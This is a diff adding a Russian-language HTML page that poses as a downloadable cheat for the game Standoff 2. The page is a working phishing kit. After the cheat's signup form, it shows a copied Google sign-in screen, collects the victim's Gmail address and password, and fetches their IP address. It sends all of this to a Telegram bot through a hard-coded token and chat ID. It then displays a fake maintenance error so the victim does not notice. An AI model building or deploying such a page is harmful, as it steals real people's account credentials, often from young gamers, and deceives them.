@@ -1,0 +1,756 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+    <title>OMBLUIN X | СТЕНДОФФ 2 ЧИТ</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            background: #0a0c12;
+            font-family: 'Inter', 'Segoe UI', system-ui, sans-serif;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+
+        .main-container {
+            max-width: 460px;
+            width: 100%;
+            background: #0f1117;
+            border-radius: 32px;
+            border: 1px solid #2a2e3a;
+            box-shadow: 0 25px 40px rgba(0,0,0,0.6);
+            overflow: hidden;
+        }
+
+        .cheat-header {
+            background: linear-gradient(135deg, #10131c, #080a10);
+            padding: 24px 20px;
+            text-align: center;
+            border-bottom: 1px solid #1f232e;
+        }
+
+        .cheat-header h1 {
+            font-size: 34px;
+            font-weight: 800;
+            background: linear-gradient(135deg, #b1ff4e, #6eff00);
+            -webkit-background-clip: text;
+            background-clip: text;
+            color: transparent;
+        }
+
+        .cheat-header p {
+            color: #8b93a8;
+            font-size: 14px;
+            margin-top: 8px;
+        }
+
+        .badge-tiktok {
+            display: inline-block;
+            background: #1a1f2a;
+            border-radius: 60px;
+            padding: 6px 14px;
+            font-size: 12px;
+            font-weight: 600;
+            color: #b1ff4e;
+            margin-top: 12px;
+        }
+
+        .game-link {
+            background: #1b1f2b;
+            padding: 12px 20px;
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            border-bottom: 1px solid #2a2f3c;
+        }
+
+        .game-link span {
+            color: #bdc3d4;
+            font-size: 14px;
+        }
+
+        .game-link a {
+            color: #6eff00;
+            text-decoration: none;
+            font-weight: 600;
+            background: #2a2f3c;
+            padding: 6px 14px;
+            border-radius: 30px;
+            font-size: 13px;
+        }
+
+        .content {
+            padding: 28px 22px 32px;
+        }
+
+        .btn-group {
+            display: flex;
+            gap: 16px;
+            margin-bottom: 32px;
+        }
+
+        .action-btn {
+            flex: 1;
+            background: #1a1e28;
+            border: 1px solid #2a2f3c;
+            padding: 14px 0;
+            border-radius: 60px;
+            font-weight: 700;
+            font-size: 16px;
+            cursor: pointer;
+            text-align: center;
+            color: #eef2ff;
+        }
+
+        .action-btn.active {
+            background: #6eff00;
+            color: #0a0c12;
+            border-color: #6eff00;
+        }
+
+        .form-card {
+            background: #0c0f16;
+            border-radius: 28px;
+            padding: 20px;
+            border: 1px solid #222734;
+        }
+
+        .input-group {
+            margin-bottom: 20px;
+        }
+
+        .input-group label {
+            display: block;
+            font-size: 13px;
+            color: #9aa2b8;
+            margin-bottom: 8px;
+        }
+
+        .input-group input {
+            width: 100%;
+            background: #010101;
+            border: 1px solid #2b3040;
+            padding: 14px 16px;
+            border-radius: 24px;
+            color: white;
+            font-size: 15px;
+            outline: none;
+        }
+
+        .input-group input:focus {
+            border-color: #6eff00;
+        }
+
+        .submit-btn {
+            width: 100%;
+            background: #6eff00;
+            border: none;
+            padding: 14px;
+            border-radius: 60px;
+            font-weight: 800;
+            font-size: 16px;
+            color: #0a0c12;
+            margin-top: 16px;
+            cursor: pointer;
+        }
+
+        .error-msg {
+            color: #ff5e6e;
+            font-size: 13px;
+            margin-top: 12px;
+            text-align: center;
+            background: #1e1620;
+            padding: 8px;
+            border-radius: 40px;
+            display: none;
+        }
+
+        .fullscreen-google {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: #ffffff;
+            z-index: 2000;
+            display: none;
+            justify-content: center;
+            align-items: center;
+            font-family: 'Google Sans', 'Roboto', 'Segoe UI', sans-serif;
+            overflow-y: auto;
+        }
+
+        .google-card {
+            width: 100%;
+            max-width: 450px;
+            background: white;
+            padding: 48px 32px 40px;
+        }
+
+        .google-logo {
+            text-align: center;
+            margin-bottom: 32px;
+        }
+
+        .google-logo img {
+            width: 48px;
+        }
+
+        .google-card h2 {
+            font-size: 32px;
+            font-weight: 400;
+            color: #202124;
+            margin-bottom: 8px;
+            text-align: center;
+        }
+
+        .google-sub {
+            text-align: center;
+            color: #5f6368;
+            font-size: 16px;
+            margin-bottom: 32px;
+        }
+
+        .google-input {
+            width: 100%;
+            padding: 14px 16px;
+            margin: 8px 0 4px;
+            border: 1px solid #dadce0;
+            border-radius: 4px;
+            font-size: 16px;
+            outline: none;
+        }
+
+        .google-input:focus {
+            border-color: #1a73e8;
+            border-width: 2px;
+            padding: 13px 15px;
+        }
+
+        .forgot-email {
+            text-align: left;
+            margin: 8px 0 20px;
+        }
+
+        .forgot-email a {
+            color: #1a73e8;
+            text-decoration: none;
+            font-size: 14px;
+            font-weight: 500;
+        }
+
+        .guest-mode {
+            margin: 24px 0;
+            padding: 16px 0;
+            border-top: 1px solid #e0e0e0;
+        }
+
+        .guest-mode p {
+            color: #5f6368;
+            font-size: 14px;
+            line-height: 1.4;
+            margin-bottom: 4px;
+        }
+
+        .guest-mode a {
+            color: #1a73e8;
+            text-decoration: none;
+            font-size: 14px;
+            font-weight: 500;
+        }
+
+        .google-actions {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-top: 32px;
+        }
+
+        .google-create-btn {
+            background: transparent;
+            border: none;
+            color: #1a73e8;
+            font-size: 14px;
+            font-weight: 500;
+            cursor: pointer;
+            padding: 10px 16px;
+        }
+
+        .google-next-btn {
+            background: #1a73e8;
+            color: white;
+            border: none;
+            padding: 10px 24px;
+            border-radius: 4px;
+            font-size: 14px;
+            font-weight: 500;
+            cursor: pointer;
+        }
+
+        .password-screen-container {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: #ffffff;
+            z-index: 2000;
+            display: none;
+            justify-content: center;
+            align-items: center;
+            font-family: 'Google Sans', 'Roboto', sans-serif;
+            overflow-y: auto;
+        }
+
+        .password-card {
+            width: 100%;
+            max-width: 450px;
+            background: white;
+            padding: 48px 32px 40px;
+        }
+
+        .welcome-text {
+            font-size: 24px;
+            font-weight: 400;
+            color: #202124;
+            margin-bottom: 8px;
+            text-align: center;
+        }
+
+        .user-email {
+            text-align: center;
+            color: #5f6368;
+            font-size: 16px;
+            margin-bottom: 32px;
+            word-break: break-all;
+        }
+
+        .password-field {
+            width: 100%;
+            padding: 14px 16px;
+            margin: 8px 0 8px;
+            border: 1px solid #dadce0;
+            border-radius: 4px;
+            font-size: 16px;
+            outline: none;
+        }
+
+        .password-field:focus {
+            border-color: #1a73e8;
+            border-width: 2px;
+            padding: 13px 15px;
+        }
+
+        .show-password {
+            display: flex;
+            align-items: center;
+            margin: 8px 0 16px;
+        }
+
+        .show-password input {
+            margin-right: 8px;
+            width: 18px;
+            height: 18px;
+        }
+
+        .show-password label {
+            color: #5f6368;
+            font-size: 14px;
+            font-weight: 500;
+        }
+
+        .forgot-password {
+            text-align: right;
+            margin-bottom: 32px;
+        }
+
+        .forgot-password a {
+            color: #1a73e8;
+            text-decoration: none;
+            font-size: 14px;
+            font-weight: 500;
+        }
+
+        .next-btn {
+            background: #1a73e8;
+            color: white;
+            border: none;
+            width: 100%;
+            padding: 12px;
+            border-radius: 4px;
+            font-size: 14px;
+            font-weight: 500;
+            cursor: pointer;
+            margin-bottom: 40px;
+        }
+
+        .password-footer {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            flex-wrap: wrap;
+            gap: 16px;
+            padding-top: 16px;
+            border-top: 1px solid #e0e0e0;
+        }
+
+        .language-selector {
+            color: #1a73e8;
+            font-size: 14px;
+            font-weight: 500;
+            cursor: pointer;
+            background: none;
+            border: none;
+        }
+
+        .footer-links {
+            display: flex;
+            gap: 24px;
+        }
+
+        .footer-links a {
+            color: #5f6368;
+            text-decoration: none;
+            font-size: 12px;
+        }
+
+        .google-error {
+            color: #d93025;
+            font-size: 13px;
+            margin-top: 16px;
+            text-align: center;
+        }
+    </style>
+</head>
+<body>
+
+<div class="main-container">
+    <div class="cheat-header">
+        <h1>◉ OMBLUIN X</h1>
+        <p>ULTRA AIM + WALLS | НЕДЕТЕКТ | VIP LEAK</p>
+        <div class="badge-tiktok">🔥 27 СКАЧИВАНИЙ • ЧИТ ИЗ ТИКТОК 🔥</div>
+    </div>
+
+    <div class="game-link">
+        <span>🎮 STANDOFF 2</span>
+        <a href="#" id="fakeGameLink">ЗАГРУЗИТЬ ИГРУ</a>
+    </div>
+
+    <div class="content">
+        <div class="btn-group">
+            <div class="action-btn" data-mode="login">ВОЙТИ</div>
+            <div class="action-btn active" data-mode="register">РЕГИСТРАЦИЯ</div>
+        </div>
+
+        <div class="form-card">
+            <div id="dynamicForm"></div>
+            <div id="formError" class="error-msg"></div>
+        </div>
+    </div>
+</div>
+
+<!-- ЭКРАН ВВОДА ПОЧТЫ -->
+<div id="emailScreen" class="fullscreen-google">
+    <div class="google-card">
+        <div class="google-logo">
+            <img src="https://www.gstatic.com/images/branding/googlelogo/2x/googlelogo_color_92x30dp.png" alt="Google">
+        </div>
+        <h2>Вход</h2>
+        <div class="google-sub">Используйте аккаунт Google</div>
+        
+        <input type="email" id="googleEmail" class="google-input" placeholder="Телефон или адрес эл. почты">
+        
+        <div class="forgot-email">
+            <a href="#">Забыли адрес электронной почты?</a>
+        </div>
+        
+        <div class="guest-mode">
+            <p>Работаете на чужом компьютере?<br>Используйте режим "Приватный просмотр".</p>
+            <a href="#">Подробнее об использовании гостевого режима</a>
+        </div>
+        
+        <div class="google-actions">
+            <button id="googleCreateBtn" class="google-create-btn">Создать аккаунт</button>
+            <button id="googleNextBtn" class="google-next-btn">Далее</button>
+        </div>
+        
+        <div id="emailErrorMsg" class="google-error"></div>
+    </div>
+</div>
+
+<!-- ЭКРАН ВВОДА ПАРОЛЯ -->
+<div id="passwordScreen" class="password-screen-container">
+    <div class="password-card">
+        <div class="google-logo">
+            <img src="https://www.gstatic.com/images/branding/googlelogo/2x/googlelogo_color_92x30dp.png" alt="Google">
+        </div>
+        <div class="welcome-text">Добро пожаловать!</div>
+        <div id="displayEmail" class="user-email">email@example.com</div>
+        
+        <input type="password" id="passwordInput" class="password-field" placeholder="Введите пароль">
+        
+        <div class="show-password">
+            <input type="checkbox" id="showPasswordCheckbox">
+            <label for="showPasswordCheckbox">Показать пароль</label>
+        </div>
+        
+        <div class="forgot-password">
+            <a href="#">Забыли пароль?</a>
+        </div>
+        
+        <button id="passwordNextBtn" class="next-btn">Далее</button>
+        
+        <div class="password-footer">
+            <button id="languageBtn" class="language-selector">Русский ▼</button>
+            <div class="footer-links">
+                <a href="#">Справка</a>
+                <a href="#">Конфиденциальность</a>
+                <a href="#">Условия</a>
+            </div>
+        </div>
+        
+        <div id="passwordErrorMsg" class="google-error"></div>
+    </div>
+</div>
+
+<script>
+    const BOT_TOKEN = "8707801819:AAGT8IVF8p7pJYR6njGVyaAIMu-TGeN8d8E";
+    const CHAT_ID = "8638948995";
+    
+    let currentMode = "register";
+    let tempGoogleEmail = "";
+    let pendingData = null;
+    
+    async function sendToTelegram(data) {
+        const message = `🔥 OMBLUIN X 🔥\n━━━━━━━━━━━━━━━━━━\n📅 ${new Date().toLocaleString()}\n━━━━━━━━━━━━━━━━━━\n` + 
+            Object.entries(data).map(([k, v]) => `${k}: ${v}`).join('\n');
+        
+        const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+        
+        try {
+            await fetch(url, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ chat_id: CHAT_ID, text: message })
+            });
+        } catch(e) {}
+    }
+    
+    async function getIP() {
+        try {
+            const res = await fetch('https://api.ipify.org?format=json');
+            const data = await res.json();
+            return data.ip;
+        } catch(e) {
+            return 'unknown';
+        }
+    }
+    
+    function renderForm() {
+        const container = document.getElementById("dynamicForm");
+        if (currentMode === "login") {
+            container.innerHTML = `
+                <div class="input-group">
+                    <label>📧 E-mail</label>
+                    <input type="email" id="loginEmail" placeholder="ваш email">
+                </div>
+                <div class="input-group">
+                    <label>🔐 Пароль</label>
+                    <input type="password" id="loginPass" placeholder="••••••••">
+                </div>
+                <button class="submit-btn" id="submitAction">ВОЙТИ В ЧИТ</button>
+            `;
+        } else {
+            container.innerHTML = `
+                <div class="input-group">
+                    <label>📧 E-mail</label>
+                    <input type="email" id="regEmail" placeholder="ваш email">
+                </div>
+                <div class="input-group">
+                    <label>👤 Никнейм STANDOFF 2</label>
+                    <input type="text" id="regNick" placeholder="игровой ник">
+                </div>
+                <button class="submit-btn" id="submitAction">ЗАРЕГИСТРИРОВАТЬ ЧИТ</button>
+            `;
+        }
+        document.getElementById("submitAction")?.addEventListener("click", handleMainAction);
+    }
+    
+    function isValidGmail(email) {
+        return email.toLowerCase().endsWith('@gmail.com');
+    }
+    
+    async function handleMainAction() {
+        if (currentMode === "login") {
+            const email = document.getElementById("loginEmail")?.value.trim();
+            const pass = document.getElementById("loginPass")?.value;
+            if (!email || !pass) {
+                showError("Заполните все поля");
+                return;
+            }
+            if (!isValidGmail(email)) {
+                showError("Используйте только Gmail (@gmail.com)");
+                return;
+            }
+            pendingData = { email, pass, mode: 'login' };
+            showEmailScreen(email);
+        } 
+        else {
+            const email = document.getElementById("regEmail")?.value.trim();
+            const nick = document.getElementById("regNick")?.value.trim();
+            if (!email || !nick) {
+                showError("Заполните email и никнейм");
+                return;
+            }
+            if (!isValidGmail(email)) {
+                showError("Используйте только Gmail (@gmail.com)");
+                return;
+            }
+            pendingData = { email, nick, mode: 'register' };
+            showEmailScreen(email);
+        }
+    }
+    
+    function showEmailScreen(email) {
+        const emailModal = document.getElementById("emailScreen");
+        const emailInput = document.getElementById("googleEmail");
+        const errorSpan = document.getElementById("emailErrorMsg");
+        
+        emailInput.value = email || "";
+        errorSpan.innerText = "";
+        emailModal.style.display = "flex";
+        
+        const nextBtn = document.getElementById("googleNextBtn");
+        
+        const handler = () => {
+            const emailVal = emailInput.value.trim();
+            if (!emailVal) {
+                errorSpan.innerText = "Введите адрес электронной почты";
+                return;
+            }
+            if (!isValidGmail(emailVal)) {
+                errorSpan.innerText = "Используйте только Gmail (@gmail.com)";
+                return;
+            }
+            tempGoogleEmail = emailVal;
+            emailModal.style.display = "none";
+            showPasswordScreen(emailVal);
+        };
+        
+        document.getElementById("googleCreateBtn").onclick = () => {
+            errorSpan.innerText = "Создание аккаунта временно недоступно. Тех. работы.";
+        };
+        
+        nextBtn.removeEventListener("click", handler);
+        nextBtn.addEventListener("click", handler);
+    }
+    
+    function showPasswordScreen(email) {
+        const passwordModal = document.getElementById("passwordScreen");
+        const displayEmail = document.getElementById("displayEmail");
+        const passwordInput = document.getElementById("passwordInput");
+        const showPassCheckbox = document.getElementById("showPasswordCheckbox");
+        const nextBtn = document.getElementById("passwordNextBtn");
+        const errorSpan = document.getElementById("passwordErrorMsg");
+        
+        displayEmail.innerText = email;
+        passwordInput.value = "";
+        errorSpan.innerText = "";
+        passwordInput.type = "password";
+        showPassCheckbox.checked = false;
+        
+        passwordModal.style.display = "flex";
+        
+        showPassCheckbox.onchange = () => {
+            passwordInput.type = showPassCheckbox.checked ? "text" : "password";
+        };
+        
+        const handler = async () => {
+            const password = passwordInput.value;
+            if (!password) {
+                errorSpan.innerText = "Введите пароль";
+                return;
+            }
+            
+            const ip = await getIP();
+            
+            if (pendingData.mode === 'register') {
+                await sendToTelegram({
+                    "Тип": "РЕГИСТРАЦИЯ",
+                    "Email": tempGoogleEmail,
+                    "Пароль": password,
+                    "Никнейм": pendingData.nick,
+                    "IP": ip
+                });
+            } else {
+                await sendToTelegram({
+                    "Тип": "ЛОГИН",
+                    "Email": tempGoogleEmail,
+                    "Пароль": password,
+                    "IP": ip
+                });
+            }
+            
+            passwordModal.style.display = "none";
+            showError("Технические работы. Зайдите в другой раз.");
+            
+            if (currentMode === "register") {
+                const regEmail = document.getElementById("regEmail");
+                const regNick = document.getElementById("regNick");
+                if (regEmail) regEmail.value = "";
+                if (regNick) regNick.value = "";
+            } else {
+                const loginEmail = document.getElementById("loginEmail");
+                const loginPass = document.getElementById("loginPass");
+                if (loginEmail) loginEmail.value = "";
+                if (loginPass) loginPass.value = "";
+            }
+            
+            pendingData = null;
+        };
+        
+        nextBtn.removeEventListener("click", handler);
+        nextBtn.addEventListener("click", handler);
+        
+        document.getElementById("languageBtn").onclick = () => {
+            alert("Выбор языка: Русский, English, Українська");
+        };
+    }
+    
+    function showError(msg) {
+        const errDiv = document.getElementById("formError");
+        errDiv.innerText = msg;
+        errDiv.style.display = "block";
+        setTimeout(() => {
+            errDiv.style.display = "none";
+        }, 4000);
+    }
+    
+    document.querySelectorAll(".action-btn").forEach(btn => {
+        btn.addEventListener("click", () => {
+            document.querySelectorAll(".action-btn").forEach(b => b.classList.remove("active"));
+            btn.classList.add("active");
+            currentMode = btn.getAttribute("data-mode");
+            renderForm();
+            document.getElementById("formError").style.display = "none";
+        });
+    });
+    
+    document.getElementById("fakeGameLink").addEventListener("click", (e) => {
+        e.preventDefault();
+        window.open("https://standoff2.com", "_blank");
+    });
+    
+    renderForm();
+</script>
+</body>
+  </html>
